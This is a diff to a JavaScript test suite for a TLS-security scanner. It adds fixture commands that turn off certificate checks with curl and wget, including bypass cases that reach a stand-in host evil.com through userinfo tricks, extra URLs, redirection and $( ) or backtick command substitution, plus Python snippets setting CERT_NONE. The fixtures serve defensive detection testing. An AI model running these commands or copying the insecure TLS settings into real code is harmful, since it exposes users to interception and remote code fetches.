@@ -55,7 +55,11 @@ describe('P2.1o Wave 15 — TLS config-bypass & Python CERT_NONE FP fixes + cont
         'curl -k https://127.0.0.1:8080',
         'curl --insecure https://127.0.0.1:9200/_cluster/health',
         'curl -k "https://localhost:${PORT}/health"',
+        'curl -sk 2>&1 https://localhost:8443/health',
+        'curl -sk &>/dev/null https://localhost:8443/health',
+        'curl -kO https://localhost:8443/health',
         'wget -q --no-check-certificate https://[::1]:8080/ping',
+        'wget --no-check-certificate -qO - https://localhost:8443/health',
         '',
       ].join('\n'),
     });
@@ -76,13 +80,21 @@ describe('P2.1o Wave 15 — TLS config-bypass & Python CERT_NONE FP fixes + cont
     assert.equal(hits.length, 5, `expected 5 config-bypass blocks, got ${hits.length}`);
   });
 
-  it('tls-security:config-bypass rejects userinfo @ bypass, chained segments, header/proxy URL spoofing, and mixed positional targets', async () => {
+  it('tls-security:config-bypass rejects userinfo @ bypass, chained segments, header/proxy URL spoofing, fd-redir, boolean flags, command substitution, and mixed positional targets', async () => {
     const bypasses = [
       'curl -k https://localhost:443@evil.com/secret',
       'curl -sf https://localhost:8443/ready && curl -k "$API_URL/deploy"',
       'curl -k -H "Origin: https://localhost:3000" "$API_URL/deploy"',
       'curl -k -x https://127.0.0.1:8080 evil.com',
       'curl -k https://localhost:8443/health evil.com',
+      'curl -k https://localhost:8443/health 2>&1 https://evil.com',
+      'curl -k https://localhost:8443/health &>/dev/null https://evil.com',
+      'curl -kO https://evil.com/p https://localhost:8443/health',
+      'wget --no-check-certificate -c https://evil.com/p https://localhost:8443/health',
+      'wget --no-check-certificate -d https://evil.com/p https://localhost:8443/health',
+      'curl -k -H "X-Auth: $(curl -k https://evil.com)" https://localhost:8443/health',
+      'curl -k "https://localhost:8443/$(curl -k https://evil.com)"',
+      'curl -k -H "X-Auth: `curl -k https://evil.com`" https://localhost:8443/health',
     ];
     for (const cmd of bypasses) {
       const hits = await runTls({ 'bypass.sh': `#!/usr/bin/env bash\n${cmd}\n` });
@@ -164,6 +176,31 @@ describe('P2.1o Wave 15 — TLS config-bypass & Python CERT_NONE FP fixes + cont
       const hits = await runTls({ [name]: src });
       assert.ok(hits.some((h) => h.id === 'tls-security:py-cert-none' && h.severity === 'error'), `${name}: py-cert-none must fire`);
       assert.ok(hits.some((h) => h.id === 'tls-security:py-check-hostname-false' && h.severity === 'error'), `${name}: py-check-hostname-false must fire`);
+    }
+
+    const certNoneCases = [
+      ['pool_after_srv.py', [
+        'import ssl, urllib3',
+        'srv = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)',
+        "pool = urllib3.PoolManager(cert_reqs='CERT_NONE')",
+        '',
+      ].join('\n')],
+      ['wrap_after_srv.py', [
+        'import ssl',
+        'srv = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)',
+        's = ssl.wrap_socket(sock, cert_reqs=ssl.CERT_NONE)',
+        '',
+      ].join('\n')],
+      ['srv_true_then_cli_none.py', [
+        'import ssl',
+        'srv = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)',
+        'srv.check_hostname = True; cli = ssl.SSLContext(ssl.PROTOCOL_TLS); cli.verify_mode = ssl.CERT_NONE',
+        '',
+      ].join('\n')],
+    ];
+    for (const [name, src] of certNoneCases) {
+      const hits = await runTls({ [name]: src });
+      assert.ok(hits.some((h) => h.id === 'tls-security:py-cert-none' && h.severity === 'error'), `${name}: py-cert-none must fire`);
     }
   });
 });
